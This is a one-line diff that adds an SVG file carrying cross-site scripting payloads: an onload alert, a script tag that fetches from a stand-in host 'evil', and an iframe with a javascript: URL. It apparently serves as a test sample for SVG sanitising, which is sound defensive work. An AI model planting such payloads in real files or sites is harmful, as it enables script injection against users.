@@ -1,0 +1,1 @@
+<svg xmlns="http://www.w3.org/2000/svg" onload="alert(1)"><script>fetch("http://evil")</script><foreignObject><iframe src="javascript:1"/></foreignObject></svg>
